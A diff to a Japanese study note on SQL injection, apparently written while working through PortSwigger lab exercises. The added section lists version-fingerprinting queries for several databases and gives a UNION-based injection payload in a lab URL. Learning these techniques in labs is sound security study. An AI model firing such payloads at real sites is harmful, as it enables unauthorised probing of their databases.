@@ -1,5 +1,6 @@
 # サイト
 
+下記サイトで学んだことをまとめる。
 https://portswigger.net/web-security/sql-injection
 
 ## Retrieving hidden data
@@ -106,3 +107,24 @@ ny1xgw6dwrhpz7ak503k
 あとは、administratorとしてログインすればクリアとなる。
 
 ## Examining the database in SQL injection attacks
+
+DB自体の情報を集める手法について学ぶ。
+
+### Querying the database type and version
+
+Union Attackで下記クエリを投げることで、データベースの種類を調べることができる。
+
+| type       | Query                   |
+| ---------- | ----------------------- |
+| MS, MySQL  | SELECT @@version        |
+| Oracle     | SELECT * FROM v$version |
+| PostgreSQL | SELECT version()        |
+
+
+#### lab
+
+```
+/filter?category=Gifts'union+select+@@version--
+
+Make the database retrieve the strings: 'Oracle Database 11g Express Edition Release 11.2.0.2.0 - 64bit Production, PL/SQL Release 11.2.0.2.0 - Production, CORE 11.2.0.2.0 Production, TNS for Linux: Version 11.2.0.2.0 - Production, NLSRTL Version 11.2.0.2.0 - Production'
+```
